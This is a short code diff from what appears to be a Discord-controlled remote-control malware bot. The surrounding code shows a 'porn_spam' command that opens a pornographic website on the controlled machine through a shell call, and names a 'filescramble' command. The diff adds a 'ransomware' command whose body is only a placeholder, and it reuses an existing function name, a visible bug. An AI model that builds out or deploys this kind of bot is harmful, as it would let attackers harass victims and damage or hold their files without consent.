@@ -429,7 +429,16 @@ async def porn_spam(ctx):
         subprocess.Popen(f'start chrome https://beeg.com', shell=True)
         await send_embed(ctx, "spam porn Activated", "spaming porn", discord.Color.gold())
     except Exception as e:
-        await send_embed(ctx, "Error", f"Failed to open rickroll: {str(e)}", discord.Color.red())
+        await send_embed(ctx, "Error", f"Failed to open porn: {str(e)}", discord.Color.red())
+
+@bot.command(name='ransomware')
+@is_authorized()
+async def porn_spam(ctx):
+    try:
+
+        await send_embed(ctx, "test", "test", discord.Color.gold())
+    except Exception as e:
+        await send_embed(ctx, "Error", f"Failed to open test: {str(e)}", discord.Color.red())
 
 @bot.command(name='filescramble')
 @is_authorized()
